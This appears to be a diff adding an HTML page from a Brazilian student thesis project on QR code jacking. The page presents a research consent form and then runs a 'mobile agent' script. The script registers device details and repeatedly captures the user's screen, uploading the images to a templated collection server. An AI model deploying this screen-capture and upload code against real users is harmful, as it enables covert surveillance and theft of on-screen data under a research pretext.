@@ -1,0 +1,416 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Agente Móvel - QR Code Jacking TCC</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 0;
+            padding: 20px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            min-height: 100vh;
+        }
+        .container {
+            max-width: 400px;
+            margin: 0 auto;
+            background: rgba(255, 255, 255, 0.1);
+            padding: 30px;
+            border-radius: 15px;
+            backdrop-filter: blur(10px);
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.3);
+        }
+        h1 {
+            text-align: center;
+            margin-bottom: 30px;
+            font-size: 24px;
+        }
+        .termo {
+            background: rgba(255, 255, 255, 0.1);
+            padding: 20px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            font-size: 14px;
+            line-height: 1.6;
+        }
+        .checkbox-container {
+            display: flex;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+        .checkbox-container input {
+            margin-right: 10px;
+            transform: scale(1.2);
+        }
+        .btn {
+            width: 100%;
+            padding: 15px;
+            background: #4CAF50;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            cursor: pointer;
+            margin-bottom: 10px;
+            transition: background 0.3s;
+        }
+        .btn:hover {
+            background: #45a049;
+        }
+        .btn:disabled {
+            background: #666;
+            cursor: not-allowed;
+        }
+        .status {
+            text-align: center;
+            margin-top: 20px;
+            padding: 10px;
+            border-radius: 5px;
+            font-size: 14px;
+        }
+        .status.success {
+            background: rgba(76, 175, 80, 0.3);
+        }
+        .status.error {
+            background: rgba(244, 67, 54, 0.3);
+        }
+        .status.info {
+            background: rgba(33, 150, 243, 0.3);
+        }
+        .device-info {
+            background: rgba(255, 255, 255, 0.1);
+            padding: 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            font-size: 12px;
+        }
+        .screenshot-preview {
+            max-width: 100%;
+            border-radius: 8px;
+            margin-top: 10px;
+            border: 2px solid rgba(255, 255, 255, 0.3);
+        }
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔒 Pesquisa Acadêmica</h1>
+        
+        <div class="termo">
+            <h3>Termo de Consentimento</h3>
+            <p>Você está participando de uma pesquisa acadêmica sobre segurança cibernética. Ao aceitar, você autoriza:</p>
+            <ul>
+                <li>Captura de screenshots da sua tela</li>
+                <li>Coleta de informações básicas do dispositivo</li>
+                <li>Monitoramento de atividades por tempo limitado</li>
+            </ul>
+            <p><strong>Esta é uma pesquisa ética com fins educacionais.</strong></p>
+        </div>
+        
+        <div class="checkbox-container">
+            <input type="checkbox" id="consent" required>
+            <label for="consent">Aceito participar da pesquisa e autorizo a coleta de dados</label>
+        </div>
+        
+        <button class="btn" id="startBtn" onclick="startAgent()">Iniciar Participação</button>
+        
+        <div class="device-info" id="deviceInfo" style="display: none;">
+            <h4>Informações do Dispositivo:</h4>
+            <div id="deviceDetails"></div>
+        </div>
+        
+        <div class="status hidden" id="status"></div>
+        
+        <div id="screenshotArea" style="display: none;">
+            <h4>Captura de Tela:</h4>
+            <canvas id="screenshotCanvas" class="screenshot-preview"></canvas>
+            <p id="screenshotCount">Screenshots capturados: 0</p>
+        </div>
+    </div>
+
+    <script>
+        // Configurações
+        const SERVER_URL = "{{ server_url }}";
+        const SCREENSHOT_INTERVAL = 2000; // 2 segundos
+        const DEVICE_ID = generateDeviceId();
+        
+        let isAgentActive = false;
+        let screenshotCount = 0;
+        let intervalId = null;
+        
+        // Gerar ID único do dispositivo
+        function generateDeviceId() {
+            return 'device_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9);
+        }
+        
+        // Obter informações do dispositivo
+        function getDeviceInfo() {
+            return {
+                device_id: DEVICE_ID,
+                ip_address: getClientIP(),
+                user_agent: navigator.userAgent,
+                device_type: getDeviceType(),
+                os_version: getOSVersion(),
+                browser_version: getBrowserVersion(),
+                screen_resolution: screen.width + 'x' + screen.height,
+                timestamp: new Date().toISOString()
+            };
+        }
+        
+        // Obter IP do cliente (aproximado)
+        function getClientIP() {
+            // Em um ambiente real, isso seria obtido do servidor
+            return '192.168.1.100'; // IP simulado
+        }
+        
+        // Detectar tipo de dispositivo
+        function getDeviceType() {
+            const userAgent = navigator.userAgent;
+            if (/Mobile|Android|iPhone|iPad/.test(userAgent)) {
+                return 'Mobile';
+            } else if (/Tablet|iPad/.test(userAgent)) {
+                return 'Tablet';
+            } else {
+                return 'Desktop';
+            }
+        }
+        
+        // Detectar versão do OS
+        function getOSVersion() {
+            const userAgent = navigator.userAgent;
+            if (/Windows/.test(userAgent)) {
+                return 'Windows';
+            } else if (/Mac/.test(userAgent)) {
+                return 'macOS';
+            } else if (/Linux/.test(userAgent)) {
+                return 'Linux';
+            } else if (/Android/.test(userAgent)) {
+                return 'Android';
+            } else if (/iPhone|iPad/.test(userAgent)) {
+                return 'iOS';
+            }
+            return 'Unknown';
+        }
+        
+        // Detectar versão do navegador
+        function getBrowserVersion() {
+            const userAgent = navigator.userAgent;
+            if (/Chrome/.test(userAgent)) {
+                return 'Chrome';
+            } else if (/Firefox/.test(userAgent)) {
+                return 'Firefox';
+            } else if (/Safari/.test(userAgent)) {
+                return 'Safari';
+            } else if (/Edge/.test(userAgent)) {
+                return 'Edge';
+            }
+            return 'Unknown';
+        }
+        
+        // Mostrar status
+        function showStatus(message, type = 'info') {
+            const statusDiv = document.getElementById('status');
+            statusDiv.textContent = message;
+            statusDiv.className = `status ${type}`;
+            statusDiv.classList.remove('hidden');
+        }
+        
+        // Esconder status
+        function hideStatus() {
+            document.getElementById('status').classList.add('hidden');
+        }
+        
+        // Registrar dispositivo no servidor
+        async function registerDevice() {
+            try {
+                const deviceInfo = getDeviceInfo();
+                
+                const formData = new FormData();
+                formData.append('device_id', deviceInfo.device_id);
+                formData.append('ip_address', deviceInfo.ip_address);
+                formData.append('user_agent', deviceInfo.user_agent);
+                formData.append('device_type', deviceInfo.device_type);
+                formData.append('os_version', deviceInfo.os_version);
+                formData.append('browser_version', deviceInfo.browser_version);
+                formData.append('screen_resolution', deviceInfo.screen_resolution);
+                formData.append('consent_given', 'true');
+                
+                const response = await fetch(`${SERVER_URL}/api/register-device`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                const result = await response.json();
+                
+                if (result.status === 'success') {
+                    showStatus('Dispositivo registrado com sucesso!', 'success');
+                    return true;
+                } else {
+                    throw new Error(result.message || 'Erro ao registrar dispositivo');
+                }
+                
+            } catch (error) {
+                console.error('Erro ao registrar dispositivo:', error);
+                showStatus('Erro ao registrar dispositivo: ' + error.message, 'error');
+                return false;
+            }
+        }
+        
+        // Capturar screenshot real da tela
+        async function captureScreenshot() {
+            try {
+                // Usar a API de captura de tela do navegador
+                const stream = await navigator.mediaDevices.getDisplayMedia({
+                    video: {
+                        mediaSource: 'screen',
+                        width: { ideal: 1920 },
+                        height: { ideal: 1080 }
+                    }
+                });
+                
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                
+                // Aguardar o vídeo carregar
+                await new Promise(resolve => {
+                    video.onloadedmetadata = resolve;
+                });
+                
+                // Criar canvas para capturar frame
+                const canvas = document.getElementById('screenshotCanvas');
+                const ctx = canvas.getContext('2d');
+                
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                
+                // Desenhar frame no canvas
+                ctx.drawImage(video, 0, 0);
+                
+                // Parar o stream
+                stream.getTracks().forEach(track => track.stop());
+                
+                // Converter para blob
+                const blob = await new Promise(resolve => {
+                    canvas.toBlob(resolve, 'image/png', 0.9);
+                });
+                
+                // Enviar para o servidor
+                await uploadScreenshot(blob, canvas.width, canvas.height);
+                
+                // Atualizar contador
+                screenshotCount++;
+                document.getElementById('screenshotCount').textContent = 
+                    `Screenshots capturados: ${screenshotCount}`;
+                
+            } catch (error) {
+                console.error('Erro ao capturar screenshot:', error);
+                showStatus('Erro ao capturar screenshot: ' + error.message, 'error');
+            }
+        }
+        
+        // Upload do screenshot para o servidor
+        async function uploadScreenshot(blob, width, height) {
+            try {
+                const formData = new FormData();
+                formData.append('device_id', DEVICE_ID);
+                formData.append('screenshot', blob, `screenshot_${Date.now()}.png`);
+                formData.append('timestamp', new Date().toISOString());
+                formData.append('width', width.toString());
+                formData.append('height', height.toString());
+                
+                const response = await fetch(`${SERVER_URL}/api/upload-screenshot`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                const result = await response.json();
+                
+                if (result.status === 'success') {
+                    console.log('Screenshot enviado:', result.filename);
+                } else {
+                    throw new Error(result.message || 'Erro ao enviar screenshot');
+                }
+                
+            } catch (error) {
+                console.error('Erro ao enviar screenshot:', error);
+                throw error;
+            }
+        }
+        
+        // Iniciar agente
+        async function startAgent() {
+            const consentCheckbox = document.getElementById('consent');
+            
+            if (!consentCheckbox.checked) {
+                showStatus('Você deve aceitar o termo de consentimento primeiro!', 'error');
+                return;
+            }
+            
+            showStatus('Iniciando agente...', 'info');
+            
+            // Registrar dispositivo
+            const registered = await registerDevice();
+            if (!registered) {
+                return;
+            }
+            
+            // Mostrar informações do dispositivo
+            const deviceInfo = getDeviceInfo();
+            const deviceDetails = document.getElementById('deviceDetails');
+            deviceDetails.innerHTML = `
+                <p><strong>ID:</strong> ${deviceInfo.device_id}</p>
+                <p><strong>Tipo:</strong> ${deviceInfo.device_type}</p>
+                <p><strong>OS:</strong> ${deviceInfo.os_version}</p>
+                <p><strong>Navegador:</strong> ${deviceInfo.browser_version}</p>
+                <p><strong>Resolução:</strong> ${deviceInfo.screen_resolution}</p>
+            `;
+            
+            document.getElementById('deviceInfo').style.display = 'block';
+            document.getElementById('screenshotArea').style.display = 'block';
+            
+            // Desabilitar botão
+            document.getElementById('startBtn').disabled = true;
+            document.getElementById('startBtn').textContent = 'Agente Ativo';
+            
+            // Iniciar captura de screenshots
+            isAgentActive = true;
+            intervalId = setInterval(captureScreenshot, SCREENSHOT_INTERVAL);
+            
+            showStatus('Agente iniciado! Capturando screenshots...', 'success');
+            
+            // Capturar primeiro screenshot imediatamente
+            setTimeout(captureScreenshot, 1000);
+        }
+        
+        // Parar agente
+        function stopAgent() {
+            if (intervalId) {
+                clearInterval(intervalId);
+                intervalId = null;
+            }
+            isAgentActive = false;
+            showStatus('Agente parado.', 'info');
+        }
+        
+        // Inicialização
+        document.addEventListener('DOMContentLoaded', function() {
+            console.log('Agente móvel carregado');
+            console.log('Device ID:', DEVICE_ID);
+            console.log('Server URL:', SERVER_URL);
+        });
+        
+        // Limpeza ao sair
+        window.addEventListener('beforeunload', function() {
+            if (isAgentActive) {
+                stopAgent();
+            }
+        });
+    </script>
+</body>
+</html>
